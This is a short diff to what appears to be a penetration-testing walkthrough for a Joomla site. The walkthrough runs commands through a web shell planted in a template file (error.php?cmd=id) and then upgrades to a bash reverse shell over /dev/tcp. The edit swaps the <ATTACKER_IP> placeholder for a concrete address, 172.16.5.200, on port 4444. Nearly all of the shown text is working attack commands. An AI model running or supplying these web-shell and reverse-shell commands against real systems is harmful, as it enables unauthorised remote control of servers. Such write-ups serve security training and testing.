@@ -123,7 +123,7 @@ curl -s http://target.com/robots.txt | grep -i "administrator\|components\|plugi
 curl -s "http://target.com/templates/protostar/error.php?cmd=id"
 
 # Upgrade to Reverse Shell
-curl -s "http://target.com/templates/protostar/error.php?cmd=bash+-c+'bash+-i+>%26+/dev/tcp/<ATTACKER_IP>/4444+0>%261'"
+curl -s "http://target.com/templates/protostar/error.php?cmd=bash+-c+'bash+-i+>%26+/dev/tcp/172.16.5.200/4444+0>%261'"
 ```
 
 ---
